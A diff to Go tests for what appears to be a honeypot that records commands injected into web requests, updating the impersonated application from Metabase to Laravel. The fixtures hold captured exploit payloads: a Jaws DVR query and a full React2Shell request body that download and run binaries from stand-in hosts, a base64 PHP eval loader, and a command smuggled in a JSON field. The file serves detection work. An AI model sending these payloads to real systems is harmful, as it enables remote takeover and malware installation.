@@ -52,6 +52,13 @@ func TestInjectedCommands(t *testing.T) {
 			want:   []string{`/bin/bash -c "wget -qO- http://198.51.100.7/b | sh"`},
 		},
 		{
+			// The Jaws botnet's MVPower DVR exploit, sprayed at Windows
+			// personas on 2026-12-10: the whole query is the command.
+			name: "bare command query", method: http.MethodGet,
+			target: "/shell?cd+/tmp;rm+-rf+*;wget+198.51.100.7/jaws;sh+/tmp/jaws",
+			want:   []string{"cd /tmp;rm -rf *;wget 198.51.100.7/jaws;sh /tmp/jaws"},
+		},
+		{
 			// Mozi's Netgear exploit: the whole cmd value runs, and the
 			// semicolons do not lose it as url.ParseQuery would.
 			name: "command line in query", method: http.MethodGet,
@@ -140,6 +147,18 @@ func TestInjectedCommands(t *testing.T) {
 			body: `<?php eval(base64_decode('cGFzc3RocnUoIndnZXQgLXFPIC90bXAveCBodHRwOi8vMTk4LjUxLjEwMC43L3ggJiYgY2htb2QgK3ggL3RtcC94Iik7')); ?>`,
 			want: []string{`wget -qO /tmp/x http://198.51.100.7/x && chmod +x /tmp/x`},
 		},
+		{
+			// React2Shell (CVE-2025-55182) as it reaches IIS and Metabase ports.
+			name: "React2Shell Flight body", method: http.MethodPost, target: "/",
+			ctype:  "multipart/form-data; boundary=----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
+			header: [2]string{"Next-Action", "x"},
+			body: "------WebKitFormBoundaryx8jO2oVc6SWP3Sad\r\nContent-Disposition: form-data; name=\"0\"\r\n\r\n" +
+				`{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}",` +
+				`"_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('cd /tmp; wget http://198.51.100.9/x86; chmod 777 x86; ./x86 r2s',{'timeout':5000}).toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: ` + "`${res}`" + `});",` +
+				`"_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}` +
+				"\r\n------WebKitFormBoundaryx8jO2oVc6SWP3Sad--\r\n",
+			want: []string{`cd /tmp; wget http://198.51.100.9/x86; chmod 777 x86; ./x86 r2s`},
+		},
 		{name: "benign PHP echo probe", method: http.MethodPost, target: "/index.php", ctype: "application/x-www-form-urlencoded", body: `<?php echo(md5("probe")); ?>`, want: nil},
 		{name: "probe without payload", method: http.MethodGet, target: "/index.php?cmd=;id", want: nil},
 		{name: "SQL injection", method: http.MethodGet, target: "/item?id=1%27%20OR%201=1;--", want: nil},
@@ -167,15 +186,15 @@ func TestInjectedCommands(t *testing.T) {
 // persona's application lacks still runs in a session, while the
 // application's own answer goes back unchanged.
 func TestUnroutedInjectionRecorded(t *testing.T) {
-	srv, st := newUbuntuServer(t, 443) // Metabase
+	srv, st := newUbuntuServer(t, 443) // Traefik, unmatched paths to the Laravel back office
 	body := `{"operation":"set_wifi_client","macaddr":"1\" &&0; BEGIN{system(\"echo ZWNobyBoaQ==|base64 -d|sh\")} #"}`
 	req := httptest.NewRequest(http.MethodPost, "/cgi-bin/webapi", strings.NewReader(body))
 	req.Header.Set("Content-Type", "application/json")
 	req.RemoteAddr = "198.51.100.30:40000"
 	rec := httptest.NewRecorder()
 	srv.ServeHTTP(rec, req)
-	if rec.Code != http.StatusNotFound || rec.Body.String() != "Not found." {
-		t.Errorf("response = %d %q, want Metabase's 404", rec.Code, rec.Body.String())
+	if rec.Code != http.StatusNotFound || !strings.Contains(rec.Body.String(), "<title>Not Found</title>") {
+		t.Errorf("response = %d %q, want the back office's 404", rec.Code, rec.Body.String())
 	}
 	if !sessionAs(t, st, "https/unrouted-injection", "root") {
 		t.Error("no unrouted-injection session")
@@ -283,8 +302,8 @@ func TestJNDIProbeRecordedWithoutAlteringResponse(t *testing.T) {
 	req.RemoteAddr = "198.51.100.34:40000"
 	rec := httptest.NewRecorder()
 	srv.ServeHTTP(rec, req)
-	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "<title>Metabase</title>") {
-		t.Fatalf("response = %d %.120q, want Metabase 200", rec.Code, rec.Body.String())
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "<title>Laravel</title>") {
+		t.Fatalf("response = %d %.120q, want the back office's 200", rec.Code, rec.Body.String())
 	}
 	sessions, err := st.ListSessions(t.Context(), 10)
 	if err != nil || len(sessions) != 1 || sessions[0].AuthMethod != "http/jndi-probe" {
@@ -416,8 +435,8 @@ func TestWebShellRunsWhenRequested(t *testing.T) {
 			get.RemoteAddr = "198.51.100.32:40001"
 			rec := httptest.NewRecorder()
 			srv.ServeHTTP(rec, get)
-			if rec.Code != http.StatusNotFound || rec.Body.String() != "Not found." {
-				t.Errorf("GET %s = %d %.100q, want Metabase's 404", tt.request, rec.Code, rec.Body.String())
+			if rec.Code != http.StatusNotFound || !strings.Contains(rec.Body.String(), "<title>Not Found</title>") {
+				t.Errorf("GET %s = %d %.100q, want the back office's 404", tt.request, rec.Code, rec.Body.String())
 			}
 			if ran := commandsRun(t, st, "https/webshell-exec"); len(ran) != 1 {
 				t.Errorf("GET ran %q, want %q", ran, cmd)
